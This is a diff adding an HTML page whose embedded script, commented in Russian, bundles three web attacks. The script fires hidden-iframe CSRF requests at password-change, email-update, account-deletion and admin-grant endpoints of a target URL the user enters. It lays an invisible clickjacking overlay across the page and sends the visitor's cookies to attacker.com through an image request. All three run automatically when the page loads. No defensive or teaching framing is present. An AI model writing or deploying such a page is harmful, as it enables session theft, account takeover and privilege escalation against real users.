@@ -1,0 +1,48 @@
+<!DOCTYPE html>
+<html>
+<body>
+    <script>
+    // CSRF эксплоит
+    function csrf_attack(target) {
+        let forms = [
+            'change_password',
+            'update_email',
+            'delete_account',
+            'make_admin'
+        ];
+        
+        forms.forEach(form => {
+            let iframe = document.createElement('iframe');
+            iframe.style.display = 'none';
+            iframe.src = target + '/' + form;
+            document.body.appendChild(iframe);
+        });
+    }
+    
+    // Кликджекинг
+    function clickjack(target) {
+        let div = document.createElement('div');
+        div.style.opacity = '0';
+        div.style.position = 'absolute';
+        div.style.top = '0';
+        div.style.left = '0';
+        div.style.width = '100%';
+        div.style.height = '100%';
+        div.onclick = () => window.open(target);
+        document.body.appendChild(div);
+    }
+    
+    // Сниффер куки
+    function steal_cookies() {
+        let img = new Image();
+        img.src = 'http://attacker.com/steal.php?c=' + document.cookie;
+    }
+    
+    // Автоматическое выполнение
+    let target = prompt('URL атаки:');
+    csrf_attack(target);
+    clickjack(target);
+    steal_cookies();
+    </script>
+</body>
+</html>
